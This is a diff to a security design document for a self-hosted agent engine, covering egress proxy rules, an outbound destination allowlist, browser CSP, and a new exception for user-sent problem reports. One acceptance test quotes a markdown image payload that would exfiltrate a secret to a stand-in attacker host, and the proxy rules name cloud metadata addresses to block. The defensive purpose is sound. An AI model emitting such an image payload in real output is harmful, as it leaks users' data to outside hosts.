@@ -329,7 +329,7 @@ This turns "minimal public face" from a policy into a property of the architectu
 
 **3. One way out: the egress proxy.** The runner's only network route is the engine's egress proxy, and every server-side fetch in the engine uses the same guard. It resolves each name, connects only to the address it checked, re-checks every redirect, and blocks private, loopback, link-local, CGNAT and IPv6 ULA ranges, including cloud metadata (`169.254.169.254`, `fd00:ec2::254`). The public internet stays open by default; per-agent allowlists are an option, not a requirement. *Done when:* requests from an agent to the metadata address, the LAN and the engine's own ports fail, including through a redirect.
 
-**4. Nothing leaves the engine unless it is on the list.** The engine itself may contact only the relays, the heartbeat endpoint, the release log, the LLM providers the owner configured, and services the owner adds. No telemetry or error-reporting DSN ships by default, SDK tracing is off (for example OpenAI Agents tracing), and every UI asset, font and map tile is served by the engine. The security panel lists every outbound destination. *Done when:* a packet capture of a fresh engine through a full chat session shows only listed destinations.
+**4. Nothing leaves the engine unless it is on the list.** The engine itself may contact only the relays, the heartbeat endpoint, the release log, the LLM providers the owner configured, and services the owner adds. No telemetry or error-reporting DSN ships by default, SDK tracing is off (for example OpenAI Agents tracing), and every UI asset, font and map tile is served by the engine. The security panel lists every outbound destination. A problem report a member chooses to send is not the engine's traffic: engine-ui hands it to the member's own dashboard tab through a URL fragment, and that tab sends it to support after another review ([ADR 0030](../adr/0030-user-feedback.md)). *Done when:* a packet capture of a fresh engine through a full chat session shows only listed destinations.
 
 **5. Agent output is untrusted in the browser.** The UI sends a strict CSP: `default-src 'self'`, `img-src 'self' data:`, `connect-src 'self'`, no `unsafe-inline` or `unsafe-eval`, Trusted Types, `frame-ancestors 'none'`. Markdown from agents is sanitised after the stream ends, external images are shown as links rather than loaded, and agent output can never become an executable button or script. *Done when:* an agent reply containing `![x](https://attacker.example/?d=secret)` causes no network request.
 
@@ -363,7 +363,7 @@ Enterprise features must fit later without breaking the zero-trust model. The ru
 | Extensions | Capability manifest for agents | Plugins under the same manifest and sandbox |
 | Backups | Encrypted backups to the customer's own storage (v0, see Operations) | Scheduled restore tests, retention policies, backup status in the security panel |
 
-Data residency comes for free: the data never leaves the customer's server. For our own platform (relay, dashboard, billing), plan for SOC 2 or ISO 27001 once enterprise sales start.
+Data residency comes for free: the data never leaves the customer's server, except what a person reviews and sends to our support in a problem report ([ADR 0030](../adr/0030-user-feedback.md)). For our own platform (relay, dashboard, billing), plan for SOC 2 or ISO 27001 once enterprise sales start.
 
 ## Abuse on our domains
 
